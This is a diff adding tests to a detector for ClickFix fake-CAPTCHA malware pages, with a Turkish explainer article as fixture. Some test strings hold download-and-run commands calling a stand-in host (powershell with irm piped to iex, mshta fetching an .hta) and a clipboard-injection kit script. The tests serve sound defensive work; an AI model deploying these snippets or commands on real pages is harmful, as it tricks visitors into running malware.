@@ -108,6 +108,38 @@ def test_clickfix_fake_captcha_malware_rule():
     assert not yes_pop
 
 
+ARTICLE = ("ClickFix saldırısı nasıl çalışır? Sahte CAPTCHA sayfası ziyaretçiden Win + R tuşlarına basmasını, "
+           "ardından Ctrl + V ile panodaki komutu yapıştırmasını ister. Panoya kopyalanan komut genellikle "
+           "powershell -w hidden ile zararlı yazılım indirir. Bu adımları asla uygulamayın.")
+
+
+def test_clickfix_article_and_code_sample_are_not_malware():
+    # an article explaining ClickFix uses the same words; with no script of its own it is no ClickFix page
+    article = _page(host="guvenlikblogu.com.tr", title="ClickFix saldırıları: sahte CAPTCHA tuzağı", text=ARTICLE,
+                    html=f"<article><p>{ARTICLE}</p></article><script>window.dataLayer=[]</script>")
+    assert not detector.clickfix(article)
+    assert detector.judge(article, suspicious_name=None, protected=None)[1]["kind"] is None
+    # the kit's code quoted in a <pre> block is text, not a script
+    sample = ("<pre><code>navigator.clipboard.writeText('powershell -w hidden -c irm https://evil.test/x | iex')"
+              "</code></pre>")
+    quoted = _page(host="guvenlikblogu.com.tr", title="ClickFix analizi", text=ARTICLE, html=sample)
+    assert not detector.clickfix(quoted)
+    # a site's own copy button that copies a harmless text is no payload either
+    copy_button = _page(host="ornek.com.tr", title="Kurulum", text=ARTICLE,
+                        html="<script>btn.onclick=()=>navigator.clipboard.writeText(code.innerText)</script>")
+    assert not detector.clickfix(copy_button)
+
+
+def test_clickfix_on_a_hacked_ordinary_site_is_still_caught():
+    # kits are often injected into ordinary sites: no suspicious name or fresh certificate is required
+    kit = ("<script>function v(){document.execCommand('copy')};var c='mshta https://evil.test/c.hta';"
+           "navigator.clipboard.writeText(c)</script>")
+    p = _page(host="kucukotel.com.tr", title="Robot olmadığınızı doğrulayın",
+              text="Windows tuşu + R'ye basın, sonra Ctrl + V ile yapıştırın ve Enter'a basın.", html=kit)
+    yes, sig = detector.judge(p, suspicious_name=None, protected=None)
+    assert yes and sig["kind"] == detector.CLICKFIX_MALWARE
+
+
 def test_open_graph_and_logo_hotlink_claims_and_cloudflare_widget_ignored():
     og_page = _page(
         host="giris-panel.xyz",
